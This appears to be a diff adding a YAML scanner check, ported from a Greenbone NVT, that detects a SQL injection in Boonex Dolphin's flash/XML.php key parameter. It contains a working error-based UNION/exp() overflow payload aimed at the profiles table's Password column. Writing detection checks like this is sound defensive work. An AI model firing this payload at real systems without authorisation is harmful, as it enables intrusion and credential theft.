@@ -1,0 +1,94 @@
+# Boonex Dolphin < 7.3.1 flash/XML.php key parameter SQL injection (no CVE)
+#
+# The chat module action RayzSetMembershipSetting of flash/XML.php puts the key parameter into an SQL statement,
+# so a quote followed by a UNION whose exp(~(select ...)) overflows prints a database error naming the failure.
+#
+# Detection (QoD 70), under the web root and /dolphin:
+#   1. Control: the same request with a plain key=1 must answer without "Database access error. Description:".
+#   2. The request of the NVT (UNION select 1, exp(~(select*from(SELECT Password FROM profiles WHERE ID=1)x))) must
+#      print "Database access error. Description:" together with one of "Error saving setting.", "failed", " status=".
+# Only reads: the statement overflows and returns no data.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_dolphin_flash_module_sql_inj_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.807369); improvement: plain-key control (the NVT would flag a page that always prints
+# the error).
+uid: 8e59f209-8e56-459f-a7a2-15c6c796008f
+name: "Boonex Dolphin flash/XML.php key parameter SQL injection"
+description: |
+  Boonex Dolphin up to 7.3.0 inserts the key parameter of flash/XML.php (chat module, action
+  RayzSetMembershipSetting) into an SQL statement without sanitising it.
+
+  This check requests flash/XML.php under the web root and /dolphin with a plain key, then with a quote and a UNION
+  select that overflows exp(), and reports the application when only the second request prints the database error
+  text. The statement reads nothing back from the database.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [dolphin, boonex, php, mysql, sqli]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.boonex.com/dolphin"
+  # OpenVAS/Greenbone NASL 2016/gb_dolphin_flash_module_sql_inj_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {connected: false, banner: ""}
+
+  - id: set-dir
+    action: set_var
+    var_name: adir
+    var_value: ""
+    loop:
+      var: adir
+      over: ["", "/dolphin"]
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{adir}}/flash/XML.php?module=chat&action=RayzSetMembershipSetting&id=1&_t=41920&key=1 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: inject
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "ctl.connected == true"
+    send: "GET {{adir}}/flash/XML.php?module=chat&action=RayzSetMembershipSetting&id=1&_t=41920&key=%27%20UNION%20select%201,%20exp(~(select*from(SELECT%20Password%20FROM%20profiles%20WHERE%20ID=1)x));%20--%20a HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let cb = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let ib = if type_of(inj.banner) == "string" { inj.banner } else { "" };
+      let err = "Database access error. Description:";
+      let extra = stridx(ib, "Error saving setting.") >= 0 || stridx(ib, "failed") >= 0 || stridx(ib, " status=") >= 0;
+      #{ ok: ctl.connected && inj.connected && ereg("^HTTP/1[.][01] 200", cb) && ereg("^HTTP/1[.][01] 200", ib)
+            && stridx(cb, err) < 0 && stridx(ib, err) >= 0 && extra }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Boonex Dolphin flash/XML.php key parameter SQL injection"
+        description: "The key parameter of flash/XML.php printed a database error for a quote followed by an overflowing UNION select, while a plain key did not: the value reaches an SQL statement unsanitised."
+        remediation: "Upgrade Boonex Dolphin to 7.3.1 or later, or block access to the flash/ directory."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET {{adir}}/flash/XML.php?module=chat&action=RayzSetMembershipSetting with a UNION select in key returned a database access error; key=1 did not"
+      stop: true
